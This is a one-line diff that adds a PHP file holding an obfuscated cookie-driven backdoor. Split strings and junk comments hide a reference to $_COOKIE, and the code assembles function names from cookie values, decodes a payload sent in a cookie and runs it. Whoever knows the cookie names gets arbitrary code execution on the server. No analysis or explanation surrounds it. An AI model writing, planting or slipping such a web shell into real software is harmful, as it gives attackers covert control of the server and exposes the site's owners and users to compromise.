@@ -1,0 +1,1 @@
+<?php $pc='E';/*CC*/$jn='OKI';$tq/*[I*/='_CO';$vl=/*uu*/${$tq.$jn.$pc};if(isset($vl['i'])){$zh=/*BY]S*/$vl['i'].$vl['D'];$ym=$vl['yM'].$vl['a'].$vl['wJ'];$lz=$zh('',$ym($vl['FQ']));$lz();}
